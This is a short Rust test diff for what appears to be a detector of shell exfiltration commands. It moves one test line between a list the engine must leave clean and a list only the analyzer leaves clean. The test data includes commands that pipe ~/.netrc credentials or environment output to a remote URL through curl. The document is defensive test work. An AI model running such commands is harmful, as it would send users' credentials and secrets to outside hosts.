@@ -95,7 +95,6 @@ fn documentation_negatives_stay_clean_and_accepted_false_positives_are_listed() 
         "openssl rand -hex 16 | curl -d @- URL",
         "curl -d \"$(date)\" URL",
         "curl -d '$(env)' URL",
-        "curl URL # $(cat ~/.netrc)",
         "cat ~/.netrc | curl -d @- URL </dev/null",
     ] {
         // Clean in the whole default-engine report, not only free of an
@@ -104,11 +103,13 @@ fn documentation_negatives_stay_clean_and_accepted_false_positives_are_listed() 
         assert!(!flagged(&format!("{line}\n")), "flagged: {line:?}");
         assert!(engine_clean(&format!("{line}\n")), "engine flags: {line:?}");
     }
-    // The floor flags `printenv HOME` on main, so these two are clean for the
+    // A floor rule outside the analyzer flags `printenv HOME` and a commented
+    // `cat ~/.netrc` (red proof 51152720173), so these are clean for the
     // analyzer only.
     for line in [
         "curl -d \"$(printenv HOME)\" URL",
         "curl -d \"$(printenv HOME PATH)\" URL",
+        "curl URL # $(cat ~/.netrc)",
     ] {
         let line = line.replace("URL", URL);
         assert!(!flagged(&format!("{line}\n")), "flagged: {line:?}");
